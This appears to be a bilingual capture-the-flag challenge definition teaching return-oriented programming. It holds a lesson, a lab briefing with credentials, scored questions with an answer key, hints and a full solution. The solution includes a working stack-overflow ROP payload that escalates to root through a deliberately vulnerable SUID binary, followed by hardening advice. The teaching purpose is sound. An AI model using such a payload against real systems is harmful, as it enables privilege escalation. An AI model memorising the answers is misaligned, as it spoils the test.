@@ -1,0 +1,364 @@
+id: bin05-rop
+path: binary
+area: binary
+level: difficile
+score: 8
+order: 5
+tags: [binary-exploitation, rop, return-oriented-programming, pwn]
+guides: [linux-base, report, metodo]
+cwes: [121, 787]
+title: {it: "BIN05 · ROP: controllare un argomento con un gadget pop rdi; ret", en: "BIN05 · ROP: control an argument with a pop rdi; ret gadget"}
+summary:
+  it: "Un programma C legge l'input in un buffer di stack senza limiti: lo riempi oltre il bordo e sovrascrivi l'indirizzo di ritorno. Ma stavolta la funzione bersaglio pretende un ARGOMENTO (una chiave). NX e' attivo, quindi niente shellcode: devi RIUSARE codice. Concateni un gadget `pop rdi; ret` per caricare la chiave nel registro del primo argomento e poi salti a print_flag(). E' la ROP (return-oriented programming) nella sua forma minima. Poi impari a compilarlo in sicurezza."
+  en: "A C program reads input into a stack buffer with no limit: you overfill it and overwrite the saved return address. This time the target function requires an ARGUMENT (a key). NX is on, so no shellcode: you must REUSE code. You chain a `pop rdi; ret` gadget to load the key into the first-argument register and then jump to print_flag(). This is return-oriented programming (ROP) in its minimal form. Then you learn how to compile it safely."
+lesson:
+  it: |
+    ## Dal ret2win alla ROP
+    Nel ret2win si sovrascrive l'indirizzo di ritorno e si salta a una funzione che **non ha argomenti**:
+    basta l'indirizzo. Ma moltissimo codice utile vuole dei **parametri**: aprire un file, chiamare
+    `system("/bin/sh")`, impostare un uid. Con un overflow noi controlliamo lo **stack**, non i **registri** —
+    e su x86-64 gli argomenti passano nei registri. Come mettiamo un valore scelto da noi in un registro?
+
+    ## La convenzione di chiamata (System V AMD64 ABI)
+    Su Linux x86-64 i primi argomenti interi/puntatori di una funzione viaggiano **nei registri**, in ordine:
+
+    ```
+    1º arg -> RDI    2º -> RSI    3º -> RDX    4º -> RCX    5º -> R8    6º -> R9
+    ```
+
+    Quindi per chiamare `print_flag(chiave)` con la chiave giusta dobbiamo far trovare alla funzione il nostro
+    valore **in RDI**.
+
+    ## I gadget e la ROP
+    Un **gadget** e' una manciata di istruzioni gia' presenti nel binario che termina con `ret`. Il gadget piu'
+    famoso e':
+
+    ```
+    pop %rdi ; ret          (in byte: 5f c3)
+    ```
+
+    `pop %rdi` prende la parola in cima allo stack e la mette in RDI, poi `ret` salta all'indirizzo che ora sta
+    in cima allo stack. Siccome **lo stack lo controlliamo noi** (via overflow), possiamo mettere in fila:
+
+    ```
+    [ indirizzo di "pop rdi; ret" ] [ 0xC0DECAFE ] [ indirizzo di print_flag ]
+    ```
+
+    Ecco cosa succede, un `ret` dopo l'altro (da qui "return-oriented"):
+    1. `vuln()` esegue `ret` e salta al **gadget**;
+    2. il gadget fa `pop %rdi` -> RDI = `0xC0DECAFE` (la parola successiva sullo stack), poi `ret`;
+    3. quel `ret` salta a **print_flag**, che parte con RDI gia' impostato: la chiave e' giusta e stampa la flag.
+
+    Abbiamo **concatenato** pezzi di codice esistente e **controllato un argomento**: questa e' la ROP. Con
+    piu' gadget si costruiscono catene arbitrarie (e' cosi' che si aggira NX nel mondo reale).
+
+    ## Perche' sei COSTRETTO a riusare codice: NX
+    Lo stack qui e' marcato **non eseguibile** (NX / No-eXecute, detto anche DEP). Se provassi a scrivere
+    *shellcode* nel buffer e a saltarci, la CPU rifiuterebbe di eseguire quei byte. Non potendo iniettare
+    codice nuovo, l'unica strada e' **riusare** il codice gia' mappato come eseguibile (le funzioni del binario
+    e i loro frammenti): esattamente ciò che fa la ROP. **NX non ferma la ROP**, la rende necessaria.
+
+    Perche' l'esercizio sia **deterministico** per chi inizia, mancano invece due protezioni:
+    - **niente stack canary** (`-fno-stack-protector`): l'overflow dell'indirizzo di ritorno non viene rilevato;
+    - **niente PIE** (`-no-pie`): il codice sta a indirizzi **fissi**, quindi `print_flag` e il gadget si leggono
+      una volta per tutte con `nm`/`objdump` e non cambiano a ogni esecuzione.
+
+    L'obiettivo della lezione e' capire **perche'** input non limitato + queste protezioni mancanti permettono di
+    controllare l'esecuzione *e i suoi argomenti*, e come si **compila in sicurezza**.
+  en: |
+    ## From ret2win to ROP
+    In ret2win you overwrite the return address and jump to a function that takes **no arguments**: the address
+    is enough. But a lot of useful code wants **parameters**: opening a file, calling `system("/bin/sh")`,
+    setting a uid. With an overflow we control the **stack**, not the **registers** — and on x86-64 arguments go
+    in registers. So how do we put a value of our choosing into a register?
+
+    ## The calling convention (System V AMD64 ABI)
+    On Linux x86-64 the first integer/pointer arguments of a function travel **in registers**, in this order:
+
+    ```
+    1st arg -> RDI    2nd -> RSI    3rd -> RDX    4th -> RCX    5th -> R8    6th -> R9
+    ```
+
+    So to call `print_flag(key)` with the right key we must make the function find our value **in RDI**.
+
+    ## Gadgets and ROP
+    A **gadget** is a handful of instructions already present in the binary that ends in `ret`. The most famous
+    one is:
+
+    ```
+    pop %rdi ; ret          (in bytes: 5f c3)
+    ```
+
+    `pop %rdi` takes the word at the top of the stack into RDI, then `ret` jumps to the address now at the top
+    of the stack. Because **we control the stack** (via the overflow), we can line up:
+
+    ```
+    [ address of "pop rdi; ret" ] [ 0xC0DECAFE ] [ address of print_flag ]
+    ```
+
+    Here is what happens, one `ret` after another (hence "return-oriented"):
+    1. `vuln()` runs `ret` and jumps to the **gadget**;
+    2. the gadget does `pop %rdi` -> RDI = `0xC0DECAFE` (the next word on the stack), then `ret`;
+    3. that `ret` jumps to **print_flag**, which starts with RDI already set: the key is right and it prints the flag.
+
+    We **chained** pieces of existing code and **controlled an argument**: this is ROP. With more gadgets you build
+    arbitrary chains (that is how NX is bypassed in the real world).
+
+    ## Why you are FORCED to reuse code: NX
+    The stack here is marked **non-executable** (NX / No-eXecute, also called DEP). If you tried to write
+    *shellcode* into the buffer and jump to it, the CPU would refuse to run those bytes. Unable to inject new
+    code, the only way is to **reuse** the code already mapped executable (the binary's functions and their
+    fragments): exactly what ROP does. **NX does not stop ROP**, it makes it necessary.
+
+    To keep the exercise **deterministic** for beginners, two protections are instead missing:
+    - **no stack canary** (`-fno-stack-protector`): overwriting the return address is not detected;
+    - **no PIE** (`-no-pie`): the code sits at **fixed** addresses, so `print_flag` and the gadget are read once
+      with `nm`/`objdump` and do not change between runs.
+
+    The goal of the lesson is to understand **why** unbounded input plus these missing protections let you control
+    execution *and its arguments*, and how to **compile safely**.
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul nodo laboratorio della *Ditta Morandi*, **10.66.84.10**,
+    con le credenziali **utente / utente**.
+
+    Sul sistema c'e' un programma didattico SUID root: **`/usr/local/bin/vuln`** (sorgenti in
+    `/usr/local/src/vuln.c`). Legge dell'input e contiene una funzione `print_flag(chiave)` che non viene
+    mai richiamata sul percorso normale e che **pretende una chiave** esatta per stampare la flag di root.
+
+    Il binario e' compilato **-no-pie** (indirizzi fissi) e **senza canary**, ma con **NX attivo**: non puoi
+    eseguire shellcode sullo stack, devi **riusare codice** (ROP).
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. provoca un **overflow dello stack** in `vuln`, e con una **catena ROP** — gadget `pop rdi; ret` +
+       chiave + `print_flag` — chiama `print_flag` con la chiave giusta: girando come root, stampera' la flag;
+    3. leggi la flag di root e annota **la tecnica** usata, **il registro** del primo argomento nella ABI
+       System V e **la protezione** che ti costringe a riusare codice invece di iniettare shellcode.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s lab node, **10.66.84.10**, with the credentials
+    **utente / utente**.
+
+    On the system there is a SUID-root training program: **`/usr/local/bin/vuln`** (source in
+    `/usr/local/src/vuln.c`). It reads input and contains a `print_flag(key)` function that is never called on
+    a normal path and that **requires an exact key** to print the root flag.
+
+    The binary is compiled **-no-pie** (fixed addresses) and **without a canary**, but with **NX on**: you
+    cannot run shellcode on the stack, you must **reuse code** (ROP).
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. trigger a **stack overflow** in `vuln` and, with a **ROP chain** — `pop rdi; ret` gadget + key +
+       `print_flag` — call `print_flag` with the right key: running as root, it will print the flag;
+    3. read the root flag and note **the technique** used, **the register** of the first argument in the System V
+       ABI and **the protection** that forces you to reuse code instead of injecting shellcode.
+networks:
+  - {name: lan, subnet: 10.66.84.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.84.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root via ROP", en: "Root via ROP"}, points: 50, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: tecnica, points: 5, prompt: {it: "Come si chiama la tecnica che concatena frammenti di codice che terminano con `ret` per aggirare NX?", en: "What is the name of the technique that chains code fragments ending in `ret` to bypass NX?"}, answers: ["ROP", "return-oriented programming", "return oriented programming", "ret2csu", "re:(?i)\\brop\\b|return.?oriented|gadget|ret2"]}
+  - {id: registro, points: 5, prompt: {it: "Nella ABI System V x86-64, in quale registro arriva il PRIMO argomento di una funzione?", en: "In the System V x86-64 ABI, which register holds a function's FIRST argument?"}, answers: ["RDI", "rdi", "%rdi", "re:(?i)\\brdi\\b"]}
+  - {id: protezione, points: 5, prompt: {it: "Quale protezione rende lo stack non eseguibile, impedendo lo shellcode e costringendo al riuso di codice (ROP)?", en: "Which protection makes the stack non-executable, blocking shellcode and forcing code reuse (ROP)?"}, answers: ["NX", "No-eXecute", "DEP", "non-executable stack", "re:(?i)\\bnx\\b|no.?execute|\\bdep\\b|non.?exec"]}
+hints:
+  - {cost: 2, text: {it: "L'input non ha limiti: `read(0, buf, 512)` scrive fino a 512 byte in un `buf[64]`. Dai in pasto piu' di 72 byte e sovrascrivi l'indirizzo di ritorno (il programma va in crash con 'Segmentation fault' se ci metti spazzatura). L'offset e' 64 (buffer) + 8 (RBP salvato) = 72; conferma con `objdump -d /usr/local/bin/vuln | sed -n '/<vuln>:/,/ret/p'` (cerca `sub $0x40,%rsp`).", en: "The input has no limit: `read(0, buf, 512)` writes up to 512 bytes into a `buf[64]`. Feed more than 72 bytes and you overwrite the return address (the program crashes with 'Segmentation fault' if you put garbage there). The offset is 64 (buffer) + 8 (saved RBP) = 72; confirm with `objdump -d /usr/local/bin/vuln | sed -n '/<vuln>:/,/ret/p'` (look for `sub $0x40,%rsp`)."}}
+  - {cost: 4, text: {it: "Lo stack e' NX: niente shellcode, devi RIUSARE codice. `print_flag` pero' vuole un argomento (la chiave) e sulla x86-64 il primo argomento sta in RDI. Non controlli i registri, solo lo stack: ti serve un gadget `pop rdi; ret` che prenda un valore dallo stack e lo metta in RDI. Qui il gadget e' esportato come simbolo: `nm /usr/local/bin/vuln | grep -w pop_rdi_ret`.", en: "The stack is NX: no shellcode, you must REUSE code. But `print_flag` wants an argument (the key), and on x86-64 the first argument is in RDI. You don't control registers, only the stack: you need a `pop rdi; ret` gadget that takes a value off the stack into RDI. Here the gadget is exported as a symbol: `nm /usr/local/bin/vuln | grep -w pop_rdi_ret`."}}
+  - {cost: 6, text: {it: "Catena ROP (indirizzi FISSI perche' -no-pie): dopo i 72 byte di riempimento metti, impacchettati little-endian, `[gadget pop rdi; ret] [chiave] [print_flag]`. La chiave e' `0xC0DECAFE` (leggila nei sorgenti: `grep -i MAGIC /usr/local/src/vuln.c`). Indirizzi: `nm /usr/local/bin/vuln | grep -Ew 'pop_rdi_ret|print_flag'`. Payload: `python3 -c \"import sys,struct; sys.stdout.buffer.write(b'A'*72+struct.pack('<Q',GADGET)+struct.pack('<Q',0xC0DECAFE)+struct.pack('<Q',PF))\" | /usr/local/bin/vuln`.", en: "ROP chain (FIXED addresses because -no-pie): after the 72 filler bytes put, packed little-endian, `[pop rdi; ret gadget] [key] [print_flag]`. The key is `0xC0DECAFE` (read it in the source: `grep -i MAGIC /usr/local/src/vuln.c`). Addresses: `nm /usr/local/bin/vuln | grep -Ew 'pop_rdi_ret|print_flag'`. Payload: `python3 -c \"import sys,struct; sys.stdout.buffer.write(b'A'*72+struct.pack('<Q',GADGET)+struct.pack('<Q',0xC0DECAFE)+struct.pack('<Q',PF))\" | /usr/local/bin/vuln`."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.84.10          # password: utente
+    cat ~/user.txt                  # flag utente (leggibile direttamente)
+    cat ~/LEGGIMI.txt               # accenna a /usr/local/bin/vuln e a print_flag(chiave)
+    id                              # utente normale: niente sudo, niente gruppi speciali
+    ```
+
+    ## 2. Ricognizione del binario (osservazioni stile checksec)
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> bit SUID (la 's'), proprietario root: girera' come root
+    file /usr/local/bin/vuln
+    # ELF 64-bit ... no PIE (è un "executable", non "PIE/shared object") -> indirizzi FISSI
+    ```
+    Protezioni rilevanti: **No canary** (l'overflow non viene rilevato), **No PIE** (indirizzi fissi) e **NX
+    attivo** (stack non eseguibile): per questo NON si inietta shellcode, si **riusa codice** (ROP).
+
+    Leggi i sorgenti (`cat /usr/local/src/vuln.c`): il buffer e' `char buf[64]`, la lettura e'
+    `read(0, buf, 512)` (overflow garantito) e la funzione bersaglio e' `print_flag(unsigned long key)`, mai
+    chiamata, che stampa `/root/root.txt` **solo se** `key == 0xC0DECAFE`.
+
+    ## 3. Trovare l'offset (buffer + RBP salvato)
+    ```
+    objdump -d /usr/local/bin/vuln | sed -n '/<vuln>:/,/ret/p'
+    #   push   %rbp
+    #   mov    %rsp,%rbp
+    #   sub    $0x40,%rsp          <- 0x40 = 64 byte per il buffer
+    #   lea    -0x40(%rbp),%rax    <- buf sta a rbp-64
+    ```
+    Quindi: 64 (buffer) + 8 (RBP salvato) = **72 byte** prima dell'indirizzo di ritorno.
+
+    ## 4. Trovare print_flag e il gadget `pop rdi; ret` (indirizzi fissi)
+    Il binario e' `-no-pie`: gli indirizzi non cambiano e si risolvono **dinamicamente** con `nm`.
+    ```
+    nm /usr/local/bin/vuln | grep -w print_flag
+    # ................ T print_flag     (usa SEMPRE il valore del TUO binario)
+    nm /usr/local/bin/vuln | grep -w pop_rdi_ret
+    # ................ T pop_rdi_ret    <- gadget "pop rdi; ret", esportato come simbolo
+    ```
+    Verifica che il gadget sia davvero `pop %rdi; ret` (byte `5f c3`):
+    ```
+    objdump -d /usr/local/bin/vuln | grep -A2 '<pop_rdi_ret>:'
+    #   <pop_rdi_ret>:
+    #     ... 5f   pop    %rdi
+    #     ... c3   ret
+    ```
+    > In un binario reale un gadget cosi' non ha un simbolo: si cerca tra i byte (p.es. con `ROPgadget`, o
+    > scandendo l'ELF per la sequenza `5f c3` e mappando l'offset di file -> indirizzo virtuale). Qui lo
+    > esponiamo come simbolo di proposito, per restare deterministici e didattici.
+
+    La chiave e' nei sorgenti:
+    ```
+    grep -i MAGIC /usr/local/src/vuln.c          # #define MAGIC 0xC0DECAFEUL
+    ```
+
+    ## 5. Costruire la catena ROP e prendere root
+    Dopo i 72 byte di riempimento: `[gadget] [chiave] [print_flag]`, ciascuno impacchettato little-endian (8 byte).
+    ```
+    GADGET=$(nm /usr/local/bin/vuln | awk '$3=="pop_rdi_ret"{print $1}')
+    PF=$(nm /usr/local/bin/vuln | awk '$3=="print_flag"{print $1}')
+    python3 -c "import sys,struct
+    g=int('$GADGET',16); pf=int('$PF',16); key=0xC0DECAFE
+    sys.stdout.buffer.write(b'A'*72 + struct.pack('<Q',g) + struct.pack('<Q',key) + struct.pack('<Q',pf))" \
+      | /usr/local/bin/vuln
+    # == programma didattico: ROP (return-oriented programming) ==
+    # ...
+    # <-- la flag di /root/root.txt, stampata da print_flag() che gira come root
+    ```
+    Cosa succede: `vuln()` fa `ret` sull'indirizzo del **gadget**; il gadget fa `pop %rdi` (RDI = `0xC0DECAFE`,
+    la parola che hai messo dopo) e poi `ret` salta a **print_flag**; print_flag parte con RDI gia' giusto, la
+    chiave combacia e, con euid=root (bit SUID), apre `/root/root.txt` con `open/read/write` (niente shell,
+    niente problema dash) e la stampa.
+
+    > Nota: se vedi `chiave errata` hai sbagliato il valore della chiave o l'ordine della catena; se vedi
+    > `Segmentation fault` hai probabilmente l'offset o l'indirizzo del gadget errati — ricontrolla con `objdump`.
+
+    ## Perche' succede e come si corregge (il punto della lezione)
+    - **Input senza limiti** (CWE-121/787): `read(0, buf, 512)` (come `gets`/`scanf("%s")`) non conosce la
+      dimensione del buffer. Rimedio: usare **input limitato** — `fgets(buf, sizeof(buf), stdin)`, o
+      `read(0, buf, sizeof(buf))`, o `scanf("%63s")` — la dimensione del buffer e' sempre il tetto. Niente
+      overflow -> niente ROP.
+    - **Niente stack canary**: senza, l'overwrite dell'indirizzo di ritorno (e quindi tutta la catena ROP)
+      passa inosservato. Rimedio: `-fstack-protector-strong` (default su Debian): un canary alterato fa
+      abortire **prima** del `ret`.
+    - **Niente PIE, indirizzi fissi**: rendono banale indirizzare `print_flag` e il gadget. Rimedio: `-fPIE -pie`
+      + **ASLR** del kernel (`/proc/sys/kernel/randomize_va_space = 2`): gli indirizzi (e quindi i gadget)
+      cambiano a ogni esecuzione, la catena a indirizzi fissi non funziona piu'.
+    - **NX e' gia' attivo**: ha fatto il suo lavoro (niente shellcode sullo stack). Da solo non ferma la ROP —
+      per questo serve combinarlo con canary + PIE/ASLR, e con **CFI** (Control-Flow Integrity, es.
+      `-fcf-protection`, o CET/shadow stack) che spezza le catene di `ret` verificando i bersagli di salto.
+    - **Difesa in profondita'** e compilazione sicura:
+      `gcc -O2 -fstack-protector-strong -fPIE -pie -D_FORTIFY_SOURCE=2 -fcf-protection -o vuln vuln.c`.
+    - **Mai il bit SUID** su strumenti simili: `chmod u-s /usr/local/bin/vuln`. Un programma che tocca file di
+      root deve girare come servizio dedicato a privilegi minimi, non SUID root.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.84.10          # password: utente
+    cat ~/user.txt                  # user flag (directly readable)
+    cat ~/LEGGIMI.txt               # mentions /usr/local/bin/vuln and print_flag(key)
+    id                              # a normal user: no sudo, no special groups
+    ```
+
+    ## 2. Binary recon (checksec-style observations)
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> SUID bit (the 's'), owner root: it runs as root
+    file /usr/local/bin/vuln
+    # ELF 64-bit ... no PIE (an "executable", not "PIE/shared object") -> FIXED addresses
+    ```
+    Protections that matter: **No canary** (the overflow is not detected), **No PIE** (fixed addresses) and
+    **NX on** (non-executable stack): that is why you do NOT inject shellcode, you **reuse code** (ROP).
+
+    Read the source (`cat /usr/local/src/vuln.c`): the buffer is `char buf[64]`, the read is
+    `read(0, buf, 512)` (guaranteed overflow) and the target function is `print_flag(unsigned long key)`, never
+    called, which prints `/root/root.txt` **only if** `key == 0xC0DECAFE`.
+
+    ## 3. Find the offset (buffer + saved RBP)
+    ```
+    objdump -d /usr/local/bin/vuln | sed -n '/<vuln>:/,/ret/p'
+    #   push   %rbp
+    #   mov    %rsp,%rbp
+    #   sub    $0x40,%rsp          <- 0x40 = 64 bytes for the buffer
+    #   lea    -0x40(%rbp),%rax    <- buf is at rbp-64
+    ```
+    So: 64 (buffer) + 8 (saved RBP) = **72 bytes** before the return address.
+
+    ## 4. Find print_flag and the `pop rdi; ret` gadget (fixed addresses)
+    The binary is `-no-pie`: addresses do not change and are resolved **dynamically** with `nm`.
+    ```
+    nm /usr/local/bin/vuln | grep -w print_flag
+    # ................ T print_flag     (ALWAYS use the value from YOUR binary)
+    nm /usr/local/bin/vuln | grep -w pop_rdi_ret
+    # ................ T pop_rdi_ret    <- "pop rdi; ret" gadget, exported as a symbol
+    ```
+    Check that the gadget is really `pop %rdi; ret` (bytes `5f c3`):
+    ```
+    objdump -d /usr/local/bin/vuln | grep -A2 '<pop_rdi_ret>:'
+    #   <pop_rdi_ret>:
+    #     ... 5f   pop    %rdi
+    #     ... c3   ret
+    ```
+    > In a real binary such a gadget has no symbol: you search for it among the bytes (e.g. with `ROPgadget`, or
+    > by scanning the ELF for the sequence `5f c3` and mapping file offset -> virtual address). Here we expose it
+    > as a symbol on purpose, to stay deterministic and teaching-friendly.
+
+    The key is in the source:
+    ```
+    grep -i MAGIC /usr/local/src/vuln.c          # #define MAGIC 0xC0DECAFEUL
+    ```
+
+    ## 5. Build the ROP chain and take root
+    After the 72 filler bytes: `[gadget] [key] [print_flag]`, each packed little-endian (8 bytes).
+    ```
+    GADGET=$(nm /usr/local/bin/vuln | awk '$3=="pop_rdi_ret"{print $1}')
+    PF=$(nm /usr/local/bin/vuln | awk '$3=="print_flag"{print $1}')
+    python3 -c "import sys,struct
+    g=int('$GADGET',16); pf=int('$PF',16); key=0xC0DECAFE
+    sys.stdout.buffer.write(b'A'*72 + struct.pack('<Q',g) + struct.pack('<Q',key) + struct.pack('<Q',pf))" \
+      | /usr/local/bin/vuln
+    # == programma didattico: ROP (return-oriented programming) ==
+    # ...
+    # <-- the /root/root.txt flag, printed by print_flag() running as root
+    ```
+    What happens: `vuln()` does `ret` into the **gadget**'s address; the gadget does `pop %rdi` (RDI =
+    `0xC0DECAFE`, the word you placed next) and then `ret` jumps to **print_flag**; print_flag starts with RDI
+    already correct, the key matches and, with euid=root (SUID bit), it opens `/root/root.txt` with
+    `open/read/write` (no shell, no dash problem) and prints it.
+
+    > Note: if you see `chiave errata` you got the key value or the chain order wrong; if you see
+    > `Segmentation fault` you likely have the offset or the gadget address wrong — re-check with `objdump`.
+
+    ## Why it happens and how to fix it (the point of the lesson)
+    - **Unbounded input** (CWE-121/787): `read(0, buf, 512)` (like `gets`/`scanf("%s")`) does not know the
+      buffer size. Fix: use **bounded input** — `fgets(buf, sizeof(buf), stdin)`, or
+      `read(0, buf, sizeof(buf))`, or `scanf("%63s")` — the buffer size is always the ceiling. No overflow ->
+      no ROP.
+    - **No stack canary**: without it, overwriting the return address (and so the whole ROP chain) goes
+      unnoticed. Fix: `-fstack-protector-strong` (the default on Debian): a changed canary aborts **before** the
+      `ret`.
+    - **No PIE, fixed addresses**: they make addressing `print_flag` and the gadget trivial. Fix: `-fPIE -pie` +
+      kernel **ASLR** (`/proc/sys/kernel/randomize_va_space = 2`): addresses (and thus gadgets) change every
+      run, the fixed-address chain no longer works.
+    - **NX is already on**: it did its job (no shellcode on the stack). On its own it does not stop ROP — that is
+      why you combine it with canary + PIE/ASLR, and with **CFI** (Control-Flow Integrity, e.g.
+      `-fcf-protection`, or CET/shadow stack) which breaks `ret` chains by validating jump targets.
+    - **Defense in depth** and safe compilation:
+      `gcc -O2 -fstack-protector-strong -fPIE -pie -D_FORTIFY_SOURCE=2 -fcf-protection -o vuln vuln.c`.
+    - **Never the SUID bit** on tools like this: `chmod u-s /usr/local/bin/vuln`. A program that touches root's
+      files should run as a dedicated least-privilege service, not SUID root.
